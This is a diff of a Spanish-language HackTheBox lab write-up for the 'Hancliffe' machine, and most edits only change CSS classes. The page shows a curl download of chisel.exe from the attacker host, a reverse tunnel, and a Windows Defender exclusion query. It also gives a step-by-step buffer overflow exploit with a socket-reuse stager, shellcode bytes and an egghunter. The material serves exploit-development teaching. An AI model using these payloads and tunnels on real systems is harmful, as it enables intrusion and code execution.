@@ -2,7 +2,6 @@
 <html>
   <head>
   <meta charset="utf-8">
-  <script>try{if(sessionStorage.getItem("intro-vista"))document.documentElement.classList.add("sin-intro");sessionStorage.setItem("intro-vista","1")}catch(e){}</script>
   <meta name="viewport" content="width=device-width initial-scale=1" />
   <meta http-equiv="X-UA-Compatible" content="IE=edge">
   <meta name="robots" content="noindex">
@@ -315,7 +314,7 @@ PS C:\Nuxeo></span>
 <br><h3 class="post-title">Shell - clara</h3><br>
 
 <p class="plain-text">Enumerando el equipo podemos ver que esta instalado <code class="language-plaintext highlighter-rouge">Unified Remote 3</code> que tiene un <a href="https://www.exploit-db.com/exploits/49587">exploit</a> publico, sabemos que este servicio esta corriendo por puerto local <code class="language-plaintext highlighter-rouge">9512</code></p>
-<div class="language-python highlighter-rouge contenedor"><div class="highlight"><pre class="highlight">
+<div class="language-python highlighter-rouge contenedor windows"><div class="highlight"><pre class="highlight">
 <code><span class="p">PS C:\Program Files (x86)\Unified Remote 3> </span><span class="am">dir</span><span class="p">
 
     Directory: C:\Program Files (x86)\Unified Remote 3
@@ -342,7 +341,7 @@ PS C:\Program Files (x86)\Unified Remote 3></span>
 </code></pre></div></div><br>
 
 <p class="plain-text">Como desde fuera no tenemos acceso a ese puerto creamos un tunel con <code class="language-plaintext highlighter-rouge">chisel</code></p>
-<div class="language-python highlighter-rouge contenedor"><div class="highlight"><pre class="highlight">
+<div class="language-python highlighter-rouge contenedor windows"><div class="highlight"><pre class="highlight">
 <code><span class="p">PS C:\ProgramData> </span><span class="am">curl </span><span class="p">10.10.14.10/chisel.exe -o chisel.exe  
 PS C:\ProgramData> </span><span class="am">.\chisel.exe </span><span class="p">client 10.10.14.10:9999 R:socks  </span>
 </code></pre></div></div><br>
@@ -394,7 +393,7 @@ PS C:\Users\clara></span>
 </code></pre></div></div><br>
 
 <p class="plain-text">Aunque en la credencial no se especifica un usuario por descarte podemos deducir que es de <code class="language-plaintext highlighter-rouge">development</code> sin embargo la contrasña no es valida en el sistema</p>
-<div class="language-python highlighter-rouge contenedor"><div class="highlight"><pre class="highlight">
+<div class="language-python highlighter-rouge contenedor windows"><div class="highlight"><pre class="highlight">
 <code><span class="p">PS C:\Users\clara> </span><span class="am">net </span><span class="p">user
 
 User accounts for \\HANCLIFFE
@@ -426,7 +425,7 @@ PS C:\Users\development\Documents></span>
 <br><h3 class="post-title">Shell - Administrator</h3><br>
 
 <p class="plain-text">Mirando las rutas excluidas para <code class="language-plaintext highlighter-rouge">Windows Defender</code> a traves de registros podemos encontrar un binario <code class="language-plaintext highlighter-rouge">MyFirstApp.exe</code> que se encuentra en la ruta <code class="language-plaintext highlighter-rouge">C:\DevApp</code></p>
-<div class="language-python highlighter-rouge contenedor"><div class="highlight"><pre class="highlight">
+<div class="language-python highlighter-rouge contenedor windows"><div class="highlight"><pre class="highlight">
 <code><span class="p">PS C:\Users\development\Documents> </span><span class="am">reg </span><span class="p">query </span><span class="az">'HKLM\SOFTWARE\Microsoft\Windows Defender\Exclusions\Paths'</span><span class="p">  
 
 HKEY_LOCAL_MACHINE\SOFTWARE\Microsoft\Windows Defender\Exclusions\Paths
@@ -436,7 +435,7 @@ PS C:\Users\development\Documents></span>
 </code></pre></div></div><br>
 
 <p class="plain-text">En esa ruta se encuentra el <code class="language-plaintext highlighter-rouge">exe</code> ademas de un script en powershell que simplemente se encarga de reiniciar el proceso cada 3 minutos y exponerlo en el puerto <code class="language-plaintext highlighter-rouge">9999</code>, ya que es el servicio que corre en ese puerto lo descargaremos para analizarlo</p>
-<div class="language-python highlighter-rouge contenedor"><div class="highlight"><pre class="highlight">
+<div class="language-python highlighter-rouge contenedor windows"><div class="highlight"><pre class="highlight">
 <code><span class="p">PS C:\DevApp> </span><span class="am">dir</span><span class="p">
 
     Directory: C:\DevApp
@@ -548,7 +547,7 @@ Unlocked</span>
 <a href="/hackthebox/hancliffe/27.png" target="_blank"><div><p><img src="/hackthebox/hancliffe/27.png"></p></div></a>
 
 <p class="plain-text">Si el buffer reservado para el código se encuentra en <code class="language-plaintext highlighter-rouge">ebp - 62</code> enviaremos <code class="language-plaintext highlighter-rouge">A's</code> para llenar ese buffer, luego enviaremos <code class="language-plaintext highlighter-rouge">4 B's</code> para el valor que tomará <code class="language-plaintext highlighter-rouge">ebp</code>, <code class="language-plaintext highlighter-rouge">4 C's</code> que sobrescribirán la dirección de retorno y <code class="language-plaintext highlighter-rouge">30 D's</code> que solo se guardarán en el stack</p>
-<div class="language-python highlighter-rouge contenedor"><div class="highlight"><pre class="highlight">
+<div class="language-python highlighter-rouge contenedor codigo" data-lang="python"><div class="highlight"><pre class="highlight">
 <code><span class="c1">#!/usr/bin/python3</span><span class="p">
 </span><span class="o">from </span><span class="p">pwn </span><span class="o">import </span><span class="p">remote, log, sys
 
@@ -578,7 +577,7 @@ shell.sendlineafter(</span><span class="no">b</span><span class="s">"Input Your 
 </code></pre></div></div><br>
 
 <p class="plain-text">Al ejecutar el exploit podemos ver que las <code class="language-plaintext highlighter-rouge">B's</code> sobrescriben el valor de <code class="language-plaintext highlighter-rouge">ebp</code> y las <code class="language-plaintext highlighter-rouge">C's</code> sobrescriben el retorno, sin embargo solo hay una cosa que no se representó correctamente y es que de las <code class="language-plaintext highlighter-rouge">30 D's</code> enviadas solo se guardaron <code class="language-plaintext highlighter-rouge">10</code> en el stack</p>
-<div class="language-python highlighter-rouge contenedor"><div class="highlight"><pre class="highlight">
+<div class="language-python highlighter-rouge contenedor windows"><div class="highlight"><pre class="highlight">
 <code><span class="ro">0:000></span><span class="p"> g
 (2bb8.1a84): Access violation - code c0000005 (first chance)
 First chance exceptions are reported before any exception handling.
@@ -606,7 +605,7 @@ eip=43434343
 </code></pre></div></div><br>
 
 <p class="plain-text">Solo <code class="language-plaintext highlighter-rouge">10</code> bytes es muy poco incluso para otras técnicas como egghunters, por suerte según <a href="https://learn.microsoft.com/es-es/cpp/c-runtime-library/reference/strcpy-wcscpy-mbscpy?view=msvc-170#return-value">documentación</a> oficial de microsoft <code class="language-plaintext highlighter-rouge">strcpy</code> retorna un puntero al buffer de destino por lo que en <code class="language-plaintext highlighter-rouge">eax</code> se almacena la dirección del inicio de nuestro payload</p>
-<div class="language-python highlighter-rouge contenedor"><div class="highlight"><pre class="highlight">
+<div class="language-python highlighter-rouge contenedor windows"><div class="highlight"><pre class="highlight">
 <code><span class="ro">0:000></span><span class="p"> db eax
 00d6fed6  41 41 41 41 41 41 41 41-41 41 41 41 41 41 41 41  AAAAAAAAAAAAAAAA  
 00d6fee6  41 41 41 41 41 41 41 41-41 41 41 41 41 41 41 41  AAAAAAAAAAAAAAAA  
@@ -619,7 +618,7 @@ eip=43434343
 </code></pre></div></div><br>
 
 <p class="plain-text">En lugar de saltar a <code class="language-plaintext highlighter-rouge">esp</code> saltaremos a <code class="language-plaintext highlighter-rouge">eax</code>, de esta forma tendremos <code class="language-plaintext highlighter-rouge">66</code> bytes disponibles, aun no son suficientes para un shellcode pero es mejor que los <code class="language-plaintext highlighter-rouge">10</code> bytes de antes, con <code class="language-plaintext highlighter-rouge">mona</code> podemos obtener una dirección que ejecute ese <code class="language-plaintext highlighter-rouge">jmp eax</code></p>
-<div class="language-python highlighter-rouge contenedor"><div class="highlight"><pre class="highlight">
+<div class="language-python highlighter-rouge contenedor windows"><div class="highlight"><pre class="highlight">
 <code><span class="ro">0:000></span><span class="p"> !py mona jmp -r eax -m myfirstapp.exe
 Hold on...
 [+] Command used:
@@ -666,7 +665,7 @@ Hold on...
 </code></pre></div></div><br>
 
 <p class="plain-text">Ahora en la dirección de retorno ejecutaremos el <code class="language-plaintext highlighter-rouge">jmp eax</code> por lo que saltará al inicio de nuestro payload e intentará representar las <code class="language-plaintext highlighter-rouge">A's</code> que enviamos como junk</p>
-<div class="language-python highlighter-rouge contenedor"><div class="highlight"><pre class="highlight">
+<div class="language-python highlighter-rouge contenedor codigo" data-lang="python"><div class="highlight"><pre class="highlight">
 <code><span class="c1">#!/usr/bin/python3
 </span><span class="o">from </span><span class="p">pwn </span><span class="o">import </span><span class="p">remote, log, sys, p32
 
@@ -690,7 +689,7 @@ shell.sendlineafter(</span><span class="no">b</span><span class="s">"Input Your 
 </code></pre></div></div><br>
 
 <p class="plain-text">Podemos comprobarlo ejecutando el exploit, al caer en el breakpoint del salto y ejecutarlo podemos ver que ahora en <code class="language-plaintext highlighter-rouge">eip</code> están las <code class="language-plaintext highlighter-rouge">A's</code>, pero aun tenemos la limitación de solo <code class="language-plaintext highlighter-rouge">66</code> bytes, en este post veremos <code class="language-plaintext highlighter-rouge">3</code> formas de explotación</p>
-<div class="language-python highlighter-rouge contenedor"><div class="highlight"><pre class="highlight">
+<div class="language-python highlighter-rouge contenedor windows"><div class="highlight"><pre class="highlight">
 <code><span class="ro">0:000> </span><span class="p">bp 0x719023b3
 
 </span><span class="ro">0:000> </span><span class="p">g
@@ -725,7 +724,7 @@ cs=0023  ss=002b  ds=002b  es=002b  fs=0053  gs=002b             efl=00000246
 <br><h3 class="post-title">Buffer Overflow - socket reuse</h3><br>
 
 <p class="plain-text">La primera forma de explotarlo es haciendo uso de la funcion <code class="language-plaintext highlighter-rouge">recv()</code> para recibir datos de nuevo del <code class="language-plaintext highlighter-rouge">socket</code> y ahi poder enviar nuestro shellcode a ejecutar</p>
-<div class="language-python highlighter-rouge contenedor"><div class="highlight"><pre class="highlight">
+<div class="language-python highlighter-rouge contenedor windows"><div class="highlight"><pre class="highlight">
 <code><span class="ro">0:000></span><span class="p"> !py mona getiat -m myfirstapp.exe -s recv
 Hold on...
 [+] Command used:
@@ -748,7 +747,7 @@ Hold on...
 </code></pre></div></div><br>
 
 <p class="plain-text">Mirando la <a href="https://learn.microsoft.com/en-us/windows/win32/api/winsock/nf-winsock-recv">documentación</a> esta funcion requiere 4 parametros, el <code class="language-plaintext highlighter-rouge">descriptor</code> del socket, la <code class="language-plaintext highlighter-rouge">direccion</code> donde se escribiran los datos, la <code class="language-plaintext highlighter-rouge">longitud</code> maxima que podra recibir y por ultimo las <code class="language-plaintext highlighter-rouge">flags</code> que generalmente se puede dejar simplemente en <code class="language-plaintext highlighter-rouge">0</code></p>
-<div class="language-python highlighter-rouge contenedor"><div class="highlight"><pre class="highlight">
+<div class="language-python highlighter-rouge contenedor codigo" data-lang="c"><div class="highlight"><pre class="highlight">
 <code><span class="no">int </span><span class="na">recv</span><span class="p">(
   [</span><span class="mi">in</span><span class="p">]  SOCKET s,
   [</span><span class="mi">out</span><span class="p">] </span><span class="no">char   </span><span class="o">*</span><span class="p">buf,
@@ -758,7 +757,7 @@ Hold on...
 </code></pre></div></div><br>
 
 <p class="plain-text">Estos <code class="language-plaintext highlighter-rouge">argumentos</code> se pasan simplemente haciendoles un <code class="language-plaintext highlighter-rouge">push</code> en orden inverso para dejarlos en la pila, para entenderlo podemos hacer un breakpoint en el <code class="language-plaintext highlighter-rouge">recv</code>, los argumentos podemos establecerlos a nuestro gusto excepto uno, el descriptor del socket ya que al reutilizarlo necesitamos que sea el mismo que el inicial</p>
-<div class="language-python highlighter-rouge contenedor"><div class="highlight"><pre class="highlight">
+<div class="language-python highlighter-rouge contenedor windows"><div class="highlight"><pre class="highlight">
 <code><span class="ro">0:000></span><span class="p"> bp 0x71901d74
 
 </span><span class="ro">0:000></span><span class="p"> g
@@ -777,7 +776,7 @@ MyFirstApp+0x1d74:
 </code></pre></div></div><br>
 
 <p class="plain-text">Unas instrucciones antes de la llamada podemos ver como establece los argumentos, el primero que es el descriptor lo toma de <code class="language-plaintext highlighter-rouge">ebp - 0x10</code>, sabemos su ubicación pero no podemos tomarla relativa a <code class="language-plaintext highlighter-rouge">ebp</code> ya que al explotar el buffer overflow sobrescribimos este puntero, asi que podemos calcularla relativa a <code class="language-plaintext highlighter-rouge">esp</code> que sería <code class="language-plaintext highlighter-rouge">esp + 0x48</code></p>
-<div class="language-python highlighter-rouge contenedor"><div class="highlight"><pre class="highlight">
+<div class="language-python highlighter-rouge contenedor windows"><div class="highlight"><pre class="highlight">
 <code><span class="ro">0:000></span><span class="p"> u eip-6 L4
 MyFirstApp+0x1d6e:
 71901d6e 8b45f0          mov     eax,dword ptr [ebp-10h]
@@ -796,7 +795,7 @@ Evaluate expression: 72 = 00000048
 </code></pre></div></div><br>
 
 <p class="plain-text">La primera instruccion que ejecutaremos sera mover a <code class="language-plaintext highlighter-rouge">esi</code> el contenido de la direccion <code class="language-plaintext highlighter-rouge">esp + 0x48</code> para asi almacenar el descriptor antes de alterar el stack</p>
-<div class="language-python highlighter-rouge contenedor"><div class="highlight"><pre class="highlight">
+<div class="language-python highlighter-rouge contenedor codigo" data-lang="python"><div class="highlight"><pre class="highlight">
 <code><span class="c1">#!/usr/bin/python3
 </span><span class="o">from </span><span class="p">pwn </span><span class="o">import </span><span class="p">remote, log, sys, p32, asm
 
@@ -824,7 +823,7 @@ shell.sendlineafter(</span><span class="no">b</span><span class="s">"Input Your 
 </code></pre></div></div><br>
 
 <p class="plain-text">Al ejecutar la instruccion despues de saltar a <code class="language-plaintext highlighter-rouge">eax</code> podemos ver que el descriptor del socket se ha almacenado correctamente en el registro <code class="language-plaintext highlighter-rouge">esi</code> que usaremos después</p>
-<div class="language-python highlighter-rouge contenedor"><div class="highlight"><pre class="highlight">
+<div class="language-python highlighter-rouge contenedor windows"><div class="highlight"><pre class="highlight">
 <code><span class="ro">0:000></span><span class="p"> bp 0x719023b3
 
 </span><span class="ro">0:000></span><span class="p"> g
@@ -853,24 +852,24 @@ esi=0000013c</span>
 
 
 <p class="plain-text">Antes de seguir tenemos que solucionar un problema y es que si seguimos enviando instrucciones terminaremos por solaparnos con <code class="language-plaintext highlighter-rouge">esp</code>, para solucionarlo podemos restarle <code class="language-plaintext highlighter-rouge">0x64</code> al stack para que asi este arriba de <code class="language-plaintext highlighter-rouge">eip</code> y no entre en conflicto</p>
-<div class="language-python highlighter-rouge contenedor"><div class="highlight"><pre class="highlight">
+<div class="language-python highlighter-rouge contenedor codigo" data-lang="python"><div class="highlight"><pre class="highlight">
 <code><span class="p">recv </span><span class="o">+= </span><span class="p">asm(</span><span class="s">"sub esp, 0x64"</span><span class="p">)</span>
 </code></pre></div></div><br>
 
 <p class="plain-text">Ya almacenado el descriptor empezaremos a enviar los argumentos en orden inverso, el primero son las <code class="language-plaintext highlighter-rouge">flags</code> que lo dejaremos en <code class="language-plaintext highlighter-rouge">0</code>, sin embargo para evitar <code class="language-plaintext highlighter-rouge">null</code> bytes ya que pueden dar problemas ejecutaremos <code class="language-plaintext highlighter-rouge">xor ebx, ebx</code> ya que al ejecutar el xor consigo mismo el resultado será <code class="language-plaintext highlighter-rouge">0</code>, ahora podemos empujar el valor de <code class="language-plaintext highlighter-rouge">ebx</code></p>
-<div class="language-python highlighter-rouge contenedor"><div class="highlight"><pre class="highlight">
+<div class="language-python highlighter-rouge contenedor codigo" data-lang="python"><div class="highlight"><pre class="highlight">
 <code><span class="p">recv </span><span class="o">+= </span><span class="p">asm(</span><span class="s">"xor ebx, ebx"</span><span class="p">)
 recv </span><span class="o">+= </span><span class="p">asm(</span><span class="s">"push ebx"</span><span class="p">)</span>
 </code></pre></div></div><br>
 
 <p class="plain-text">El siguiente argumento es la longitud a recibir, anteriormente cuando vimos la llamada estaba establecido en <code class="language-plaintext highlighter-rouge">0x400</code> sin embargo esto puede ocasionar null bytes, asi que como <code class="language-plaintext highlighter-rouge">ebx</code> vale <code class="language-plaintext highlighter-rouge">0</code> podemos mover <code class="language-plaintext highlighter-rouge">0x04</code> a <code class="language-plaintext highlighter-rouge">bh</code> que es el registro mas alto del subregistro <code class="language-plaintext highlighter-rouge">bx</code>, y como <code class="language-plaintext highlighter-rouge">bl</code> aun vale <code class="language-plaintext highlighter-rouge">0x00</code> el registro <code class="language-plaintext highlighter-rouge">ebx</code> almacena <code class="language-plaintext highlighter-rouge">0x400</code></p>
-<div class="language-python highlighter-rouge contenedor"><div class="highlight"><pre class="highlight">
+<div class="language-python highlighter-rouge contenedor codigo" data-lang="python"><div class="highlight"><pre class="highlight">
 <code><span class="p">recv </span><span class="o">+= </span><span class="p">asm(</span><span class="s">"mov bh, 0x4"</span><span class="p">)
 recv </span><span class="o">+= </span><span class="p">asm(</span><span class="s">"push ebx"</span><span class="p">)</span>
 </code></pre></div></div><br>
 
 <p class="plain-text">Para el siguiente argumento necesitaremos visualizar la memoria en el debugger, asi que enviamos el exploit y avanzamos hasta el final de las instrucciones</p>
-<div class="language-python highlighter-rouge contenedor"><div class="highlight"><pre class="highlight">
+<div class="language-python highlighter-rouge contenedor windows"><div class="highlight"><pre class="highlight">
 <code><span class="ro">0:000> </span><span class="p">bp 0x719023b3
 </span><span class="ro">0:000></span><span class="p"> g
 Breakpoint 0 hit
@@ -898,7 +897,7 @@ cs=0023  ss=002b  ds=002b  es=002b  fs=0053  gs=002b             efl=00000246
 </code></pre></div></div><br>
 
 <p class="plain-text">Nuestra idea será que el nuevo buffer se escriba en un punto intermedio de las <code class="language-plaintext highlighter-rouge">A's</code> para que sigan ejecutando las instrucciones hasta que en un momento llegue al shellcode, <code class="language-plaintext highlighter-rouge">esp + 0x64</code> es un buen lugar, casi al final de todas las <code class="language-plaintext highlighter-rouge">A's</code></p>
-<div class="language-python highlighter-rouge contenedor"><div class="highlight"><pre class="highlight">
+<div class="language-python highlighter-rouge contenedor windows"><div class="highlight"><pre class="highlight">
 <code><span class="ro">0:000> </span><span class="p">db esp
 00f9feb0  00 04 00 00 00 00 00 00-65 21 90 71 d6 fe f9 00  ........e!.q....  
 00f9fec0  28 3b 7d 00 fe ff ff ff-14 ff f9 00 e5 5f 6e 76  (;}.........._nv  
@@ -921,23 +920,23 @@ cs=0023  ss=002b  ds=002b  es=002b  fs=0053  gs=002b             efl=00000246
 </code></pre></div></div><br>
 
 <p class="plain-text">Para almacenar la dirección <code class="language-plaintext highlighter-rouge">esp + 0x64</code> donde se escribira el buffer podemos usar <code class="language-plaintext highlighter-rouge">lea</code> y una vez guardado en el registro <code class="language-plaintext highlighter-rouge">ebx</code> empujamos el puntero al buffer al stack</p>
-<div class="language-python highlighter-rouge contenedor"><div class="highlight"><pre class="highlight">
+<div class="language-python highlighter-rouge contenedor codigo" data-lang="python"><div class="highlight"><pre class="highlight">
 <code><span class="p">recv </span><span class="o">+= </span><span class="p">asm(</span><span class="s">"lea ebx, [esp + 0x64]"</span><span class="p">)
 </span><span class="p">recv</span><span class="o"> += </span><span class="p">asm(</span><span class="s">"push ebx"</span><span class="p">)</span>
 </code></pre></div></div><br>
 
 <p class="plain-text">Solo nos queda el ultimo valor que es el <code class="language-plaintext highlighter-rouge">descriptor</code> de socket, como ya lo habiamos almacenado en <code class="language-plaintext highlighter-rouge">esi</code> solo nos queda ejecutar <code class="language-plaintext highlighter-rouge">push</code> para empujarlo al stack</p>
-<div class="language-python highlighter-rouge contenedor"><div class="highlight"><pre class="highlight">
+<div class="language-python highlighter-rouge contenedor codigo" data-lang="python"><div class="highlight"><pre class="highlight">
 <code><span class="p">recv </span><span class="o">+= </span><span class="p">asm(</span><span class="s">"push esi"</span><span class="p">)</span>
 </code></pre></div></div><br>
 
 <p class="plain-text">Finalmente solo nos queda llamar al desreferenciado de la <code class="language-plaintext highlighter-rouge">IAT</code> de la función <code class="language-plaintext highlighter-rouge">recv()</code></p>
-<div class="language-python highlighter-rouge contenedor"><div class="highlight"><pre class="highlight">
+<div class="language-python highlighter-rouge contenedor codigo" data-lang="python"><div class="highlight"><pre class="highlight">
 <code><span class="p">recv </span><span class="o">+= </span><span class="p">asm(</span><span class="s">"call [0x719082ac]"</span><span class="p">)</span>
 </code></pre></div></div><br>
 
 <p class="plain-text">Nuestro stager final se ve de esta forma, y ya que solo pesa <code class="language-plaintext highlighter-rouge">25</code> bytes entra sin ningun problema en los <code class="language-plaintext highlighter-rouge">66</code> bytes disponibles que tenemos de espacio con la limitación</p>
-<div class="language-python highlighter-rouge contenedor"><div class="highlight"><pre class="highlight">
+<div class="language-python highlighter-rouge contenedor codigo" data-lang="python"><div class="highlight"><pre class="highlight">
 <code><span class="p">recv</span><span class="o">  =</span><span class="no"> b</span><span class="s">""</span><span class="p">
 recv</span><span class="o"> +=</span><span class="p"> asm(</span><span class="s">"mov esi, [esp + 0x48]"</span><span class="p">)  
 recv</span><span class="o"> +=</span><span class="p"> asm(</span><span class="s">"sub esp, 0x64"</span><span class="p">)
@@ -952,7 +951,7 @@ recv</span><span class="o"> +=</span><span class="p"> asm(</span><span class="s"
 </code></pre></div></div><br>
 
 <p class="plain-text">Despues de almacenar los 4 argumentos en el <code class="language-plaintext highlighter-rouge">esp</code> tenemos el orden que necesitamos para la llamada a <code class="language-plaintext highlighter-rouge">recv()</code> que recibirá el shellcode, lo escribirá en un punto intermedio de las <code class="language-plaintext highlighter-rouge">A's</code> y al retornar y seguir ejecutando llegará a este</p>
-<div class="language-python highlighter-rouge contenedor"><div class="highlight"><pre class="highlight">
+<div class="language-python highlighter-rouge contenedor windows"><div class="highlight"><pre class="highlight">
 <code><span class="ro">0:000> </span><span class="p">bp 0x719023b3
 
 </span><span class="ro">0:000> </span><span class="p">g
@@ -1011,7 +1010,7 @@ shellcode += b"\x76\x03\x5d\x8a\xe4\xcf\x8c\x29\x8d\x6a\xd1"</span>
 </code></pre></div></div><br>
 
 <p class="plain-text">Cambiaremos las <code class="language-plaintext highlighter-rouge">A's</code> por <code class="language-plaintext highlighter-rouge">0x90</code> para que ejecute <code class="language-plaintext highlighter-rouge">nop</code> y no <code class="language-plaintext highlighter-rouge">inc ecx</code>, el exploit ejecutará nuestro stager que escribirá el buffer en un punto intermedio de los nops, luego retornará y seguirá la ejecución, al terminar los nops ejecutará el shellcode</p>
-<div class="language-python highlighter-rouge contenedor"><div class="highlight"><pre class="highlight">
+<div class="language-python highlighter-rouge contenedor codigo" data-lang="python"><div class="highlight"><pre class="highlight">
 <code><span class="c1">#!/usr/bin/python3
 </span><span class="o">from </span><span class="p">pwn </span><span class="o">import </span><span class="p">remote, log, sys, p32, asm, sleep
 
@@ -1122,7 +1121,7 @@ shellcode += b"\x76\x0f\xcf\x28\xe7\xfa\xef\x9f\x08\x2f"</span>
 </code></pre></div></div><br>
 
 <p class="plain-text">Nuestro exploit final constara de <code class="language-plaintext highlighter-rouge">2</code> etapas, la primera desborda el buffer y abre un socket con <code class="language-plaintext highlighter-rouge">recv()</code>, pasado un segundo enviamos el <code class="language-plaintext highlighter-rouge">shellcode</code> y se interpretara</p>
-<div class="language-python highlighter-rouge contenedor"><div class="highlight"><pre class="highlight">
+<div class="language-python highlighter-rouge contenedor codigo" data-lang="python"><div class="highlight"><pre class="highlight">
 <code><span class="c1">#!/usr/bin/python3
 </span><span class="o">from </span><span class="p">pwn </span><span class="o">import </span><span class="p">remote, p32, asm, sleep
 
@@ -1220,7 +1219,7 @@ C:\Windows\system32></span>
 <br><h3 class="post-title">Buffer Overflow - egghunter</h3><br>
 
 <p class="plain-text">Volvemos al inicio del problema, la limitación de espacio, la pregunta que realmente debemos hacernos es si se guarda en algun otro lugar que no sea el stack, para ello enviaremos <code class="language-plaintext highlighter-rouge">w00tw00t</code> como marca para poder buscar el payload en la memoria</p>
-<div class="language-python highlighter-rouge contenedor"><div class="highlight"><pre class="highlight">
+<div class="language-python highlighter-rouge contenedor codigo" data-lang="python"><div class="highlight"><pre class="highlight">
 <code><span class="c1">#!/usr/bin/python3</span><span class="p">
 </span><span class="o">from </span><span class="p">pwn </span><span class="o">import </span><span class="p">remote, log, sys
 
@@ -1243,7 +1242,7 @@ shell.sendlineafter(</span><span class="no">b</span><span class="s">"Input Your 
 </code></pre></div></div><br>
 
 <p class="plain-text">Una vez que el programa corrompe sabemos que solo se escriben <code class="language-plaintext highlighter-rouge">10</code> bytes en el stack pero si buscamos la cadena <code class="language-plaintext highlighter-rouge">w00tw00t</code> en la memoria podemos encontrar una dirección que parece contener todas las <code class="language-plaintext highlighter-rouge">C's</code>, sin embargo también hay otras 2 direcciones que solo contienen <code class="language-plaintext highlighter-rouge">2</code> de las <code class="language-plaintext highlighter-rouge">C's</code> indicando el espacio de <code class="language-plaintext highlighter-rouge">10</code> bytes</p>
-<div class="language-python highlighter-rouge contenedor"><div class="highlight"><pre class="highlight">
+<div class="language-python highlighter-rouge contenedor windows"><div class="highlight"><pre class="highlight">
 <code><span class="ro">0:000> </span><span class="p">g
 (1c50.21b0): Access violation - code c0000005 (first chance)
 First chance exceptions are reported before any exception handling.
@@ -1270,7 +1269,7 @@ cs=0023  ss=002b  ds=002b  es=002b  fs=0053  gs=002b             efl=00010246
 </code></pre></div></div><br>
 
 <p class="plain-text">Para evitar falsos positivos enviaremos <code class="language-plaintext highlighter-rouge">4</code> bytes extra antes, de esta forma en el stack se almacenan <code class="language-plaintext highlighter-rouge">4 C's</code> y solo tiene 6 bytes de espacio restante que solo alcanzan para la cadena <code class="language-plaintext highlighter-rouge">w00tw0</code> por lo que no coincidirá con la busqueda de la cadena completa</p>
-<div class="language-python highlighter-rouge contenedor"><div class="highlight"><pre class="highlight">
+<div class="language-python highlighter-rouge contenedor codigo" data-lang="python"><div class="highlight"><pre class="highlight">
 <code><span class="p">payload  </span><span class="o">= </span><span class="no">b</span><span class="s">""</span><span class="p">
 payload</span><span class="o"> +=</span><span class="no"> b</span><span class="s">"A"</span><span class="o"> *</span><span class="mi"> 66</span><span class="p">
 payload</span><span class="o"> +=</span><span class="no"> b</span><span class="s">"B"</span><span class="o"> *</span><span class="mi"> 4</span><span class="p">
@@ -1280,7 +1279,7 @@ payload</span><span class="o"> +=</span><span class="no"> b</span><span class="s
 </code></pre></div></div><br>
 
 <p class="plain-text">Ahora al ejecutar el exploit el programa corrompe y buscando la cadena <code class="language-plaintext highlighter-rouge">w00tw00t</code> solo encontramos una coincidencia a diferencia de las 3 que habia antes</p>
-<div class="language-python highlighter-rouge contenedor"><div class="highlight"><pre class="highlight">
+<div class="language-python highlighter-rouge contenedor windows"><div class="highlight"><pre class="highlight">
 <code><span class="ro">0:000> </span><span class="p">g
 (2a34.2fa4): Access violation - code c0000005 (first chance)
 First chance exceptions are reported before any exception handling.
@@ -1305,7 +1304,7 @@ cs=0023  ss=002b  ds=002b  es=002b  fs=0053  gs=002b             efl=00010246
 </code></pre></div></div><br>
 
 <p class="plain-text">Esta dirección contiene todos los datos que enviamos, las <code class="language-plaintext highlighter-rouge">100 D's</code> se almacenan en la memoria, especificamente parece que en una región del segmento <code class="language-plaintext highlighter-rouge">heap</code></p>
-<div class="language-python highlighter-rouge contenedor"><div class="highlight"><pre class="highlight">
+<div class="language-python highlighter-rouge contenedor windows"><div class="highlight"><pre class="highlight">
 <code><span class="ro">0:000></span><span class="p"> db 0x00d7372a
 00d7372a  77 30 30 74 77 30 30 74-44 44 44 44 44 44 44 44  w00tw00tDDDDDDDD
 00d7373a  44 44 44 44 44 44 44 44-44 44 44 44 44 44 44 44  DDDDDDDDDDDDDDDD
@@ -1345,13 +1344,13 @@ Content source: 1 (target), length: 18d6</span>
 </code></pre></div></div><br>
 
 <p class="plain-text">Nuevamente para evitar problemas o solaparnos con el stack en el poco espacio que nos queda haremos que este un poco mas arriba restandole <code class="language-plaintext highlighter-rouge">0x64</code> bytes</p>
-<div class="language-python highlighter-rouge contenedor"><div class="highlight"><pre class="highlight">
+<div class="language-python highlighter-rouge contenedor codigo" data-lang="python"><div class="highlight"><pre class="highlight">
 <code><span class="p">asm(</span><span class="s">"sub esp, 0x64"</span><span class="p">)</span>
 </code></pre></div></div><br>
 
 <p class="plain-text">Ahora con mona creamos el <code class="language-plaintext highlighter-rouge">egghunter</code>, algo a tener en cuenta es que aunque el binario es <code class="language-plaintext highlighter-rouge">x86</code> la maquina victima es <code class="language-plaintext highlighter-rouge">x64</code> asi que tenemos que incluir un <code class="language-plaintext highlighter-rouge">-wow64</code></p>
 
-<div class="language-python highlighter-rouge contenedor"><div class="highlight"><pre class="highlight">
+<div class="language-python highlighter-rouge contenedor windows"><div class="highlight"><pre class="highlight">
 <code><span class="ro">0:000></span><span class="p"> !py mona egghunter -wow64
 Hold on...
 [+] Command used:
@@ -1367,7 +1366,7 @@ Hold on...
 </code></pre></div></div><br>
 
 <p class="plain-text">El <code class="language-plaintext highlighter-rouge">egghunter</code> lo que hara sera buscar en toda la memoria la cadena <code class="language-plaintext highlighter-rouge">w00tw00t</code> y ejecutar todo lo que esta despues que en este caso sera nuestro <code class="language-plaintext highlighter-rouge">shellcode</code>, el funcionamiento de este egghunter ya fue analizado en otro <a href="/exploit-development/windows-user/egghunters#wow64">post</a> sobre explotación</p>
-<div class="language-python highlighter-rouge contenedor"><div class="highlight"><pre class="highlight">
+<div class="language-python highlighter-rouge contenedor codigo" data-lang="python"><div class="highlight"><pre class="highlight">
 <code><span class="p">egghunter  </span><span class="o">= </span><span class="no">b</span><span class="s">""
 </span><span class="p">egghunter </span><span class="o">+= </span><span class="p">asm(</span><span class="s">"sub esp, 0x64"</span><span class="p">)
 </span><span class="p">egghunter </span><span class="o">+= </span><span class="no">b</span><span class="s">"</span><span class="mi">\x42\x33\xd2\x66\x81\xca\xff\x0f\x33\xdb\x42\x53\x53\x52\x53\x53\x53</span><span class="s">"  
@@ -1376,7 +1375,7 @@ Hold on...
 </code></pre></div></div><br>
 
 <p class="plain-text">Para el payload final enviaremos el <code class="language-plaintext highlighter-rouge">egghunter</code>, la basura y saltaremos a <code class="language-plaintext highlighter-rouge">eax</code> donde esta el egghunter, dejamos <code class="language-plaintext highlighter-rouge">4</code> bytes de espacio y despues enviamos el <code class="language-plaintext highlighter-rouge">egg</code> seguido del <code class="language-plaintext highlighter-rouge">shellcode</code> para que este se guarde en algun lugar de toda la memoria</p>
